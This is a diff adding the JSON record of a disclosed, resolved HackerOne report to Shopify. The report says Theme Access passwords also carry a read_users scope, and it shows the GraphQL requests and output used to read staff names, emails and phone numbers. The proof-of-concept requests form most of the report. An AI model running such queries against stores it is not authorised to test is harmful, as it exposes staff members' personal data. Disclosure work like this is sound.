@@ -1,0 +1,140 @@
+{
+  "id": 3576972,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC8zNTc2OTcy",
+  "url": "https://hackerone.com/reports/3576972",
+  "title": "Theme Access passwords could read staff-member PII through the Admin API",
+  "state": "Closed",
+  "substate": "resolved",
+  "severity_rating": "low",
+  "readable_substate": "Resolved",
+  "created_at": "2026-02-27T13:27:12.062Z",
+  "submitted_at": "2026-02-27T13:27:12.437Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "zenmeyang",
+    "url": "/zenmeyang",
+    "profile_picture_urls": {
+      "small": "/assets/avatars/default-14ffa99f59cd01423c64904352cc130ffcb6a802eadfd11777a54485749e60f2.png"
+    },
+    "is_me?": false,
+    "cleared": false,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 1382,
+    "url": "https://hackerone.com/shopify",
+    "handle": "shopify",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/fjjiC5585s8WoDGHv2M5okbJ/0310d38ec7d2e5369a68b98d485ef968a8332e5fbe896c6e25a8bb74657aa775",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/fjjiC5585s8WoDGHv2M5okbJ/0cd97045e55d2b67a8df94e34b1febbbb747582d2a2c7d9b44406a266e7c198b"
+    },
+    "permissions": [],
+    "submission_state": "open",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": true,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "Shopify",
+      "twitter_handle": "",
+      "website": "https://www.shopify.com",
+      "about": "Shopify is a multi-channel commerce platform that helps people sell online, in-store, and everywhere in between."
+    }
+  },
+  "has_bounty?": true,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": false,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": false,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [],
+  "singular_disclosure_disabled": true,
+  "disclosed_at": "2026-12-04T21:54:07.059Z",
+  "bug_reporter_agreed_on_going_public_at": "2026-11-30T08:51:11.087Z",
+  "team_member_agreed_on_going_public_at": "2026-12-04T21:54:06.809Z",
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "## Summary:\nShopify has a feature called Theme Access, where a shop owner can invite a developer to work on themes inside the shop: https://shopify.dev/docs/storefronts/themes/tools/theme-access\n\nThe access is granted through an access-token (called a \"password\"), which gives the theme developer restricted access to the Admin API of the target shop.\n\nThe documentation (linked above) states:\n\n> The app generates passwords that are scoped to grant developers with only write access to themes (write_themes).\n\nBut this is not correct. In fact, the following access-scopes are granted to the theme developer:\n\n> read_themes, read_users, write_themes\n\nImportantly, the `read_users` scope allows accessing PII of all the staff-members.\n\n## Steps To Reproduce:\n\n- Install Theme Access into your store: https://apps.shopify.com/theme-access\n- Navigate to `https://admin.shopify.com/store/${STORE_NAME}/apps/theme-kit-access/create` and type in an email you control and click \"Create password\"\n- Open the link in the email and then click \"Show password\" to show the password.\n- Using a tool like Burp Suite construct a request to `https://theme-kit-access.shopifyapps.com`:\n\n  ```http\n  POST /cli/admin/api/unstable/graphql.json HTTP/1.1\n  Host: theme-kit-access.shopifyapps.com\n  Content-Type: application/json\n  X-Shopify-Access-Token: shptka_******\n  X-Shopify-Shop: $STORE_NAME.myshopify.com\n\n  {\n    \"query\": \"query {\\n    currentAppInstallation {\\n        id\\n        app {\\n            id\\n            apiKey\\n            handle\\n            description\\n        }\\n        accessScopes {\\n            authType\\n            description\\n            handle\\n            pii\\n            resource\\n        }\\n    }\\n}\"\n  }\n  ```\n\n  Replace the `shptka_*****` string with the password you received in the previous step. And replace $STORE_NAME with the subdomain of your store.\n\n- The query should return:\n\n  ```json\n  {\n    \"data\": {\n        \"currentAppInstallation\": {\n            \"id\": \"gid://shopify/AppInstallation/████████\",\n            \"app\": {\n                \"id\": \"gid://shopify/App/████████\",\n                \"apiKey\": \"████████\",\n                \"handle\": \"theme-kit-access\",\n                \"description\": \"Manage passwords for each developer working on your themes\"\n            },\n            \"accessScopes\": [{\n                \"authType\": \"AUTHENTICATED\",\n                \"description\": \"Read users\",\n                \"handle\": \"read_users\",\n                \"pii\": [\"names\", \"emails\", \"phone_numbers\"],\n                \"resource\": \"users\"\n            }, {\n                \"authType\": \"AUTHENTICATED\",\n                \"description\": \"Modify theme templates and theme assets\",\n                \"handle\": \"write_themes\",\n                \"pii\": [],\n                \"resource\": \"themes\"\n            }, {\n                \"authType\": \"AUTHENTICATED\",\n                \"description\": \"Read theme templates and theme assets\",\n                \"handle\": \"read_themes\",\n                \"pii\": [],\n                \"resource\": \"themes\"\n            }]\n        }\n    }\n  }\n  ```\n\n  You can clearly see the 3 accessScopes that are granted.\n\n- You can also directly query staff-members using this request body:\n\n  ```json\n  {\n    \"query\": \"query {\\n    staffMembers(first:15) {\\n        nodes {\\n            id\\n            firstName\\n            lastName\\n            phone\\n            email\\n            identityEmail\\n            active\\n            accountType\\n            permissionLevel\\n            lastLogin\\n        }\\n    }\\n}\\n\"\n  }\n  ```\n\n## Impact\n\n## Summary:\nThe theme developer can access PII of staff-members in the target store.",
+  "weakness": {
+    "id": 26,
+    "name": "Improper Access Control - Generic"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [],
+  "allow_singular_disclosure_at": null,
+  "vote_count": 3,
+  "voters": [
+    "n1m0",
+    "2026",
+    "abbos_19098"
+  ],
+  "severity": {
+    "rating": "low",
+    "author_type": "Team"
+  },
+  "structured_scope": {
+    "databaseId": 37198,
+    "asset_type": "OTHER",
+    "asset_identifier": "Shopify Developed Apps",
+    "max_severity": "medium"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "id": 952446,
+      "category": "team",
+      "content": "A theme developer invited through Theme Access could use their Theme Access password to read staff-member data from the store's Admin API. The data returned included staff names, emails, and phone numbers. Theme Access passwords are meant to grant access to themes only. We now block the staff-member queries shown in this report for Theme Access passwords.",
+      "updated_at": "2026-12-04T20:45:06.359Z",
+      "can_view?": true,
+      "can_create?": false,
+      "attachments": [],
+      "user": {
+        "id": 4008554,
+        "username": "craig_shopify",
+        "name": "Craig Eplin",
+        "bio": "",
+        "cleared": false,
+        "verified": false,
+        "website": null,
+        "location": "",
+        "created_at": "2025-06-09T18:53:46.857Z",
+        "url": "https://hackerone.com/craig_shopify",
+        "hackerone_triager": false,
+        "hackerone_employee": false,
+        "user_type": "company",
+        "profile_picture_urls": {
+          "small": "/assets/avatars/default-14ffa99f59cd01423c64904352cc130ffcb6a802eadfd11777a54485749e60f2.png",
+          "medium": "/assets/avatars/default-14ffa99f59cd01423c64904352cc130ffcb6a802eadfd11777a54485749e60f2.png",
+          "xtralarge": "/assets/avatars/default-14ffa99f59cd01423c64904352cc130ffcb6a802eadfd11777a54485749e60f2.png"
+        }
+      }
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
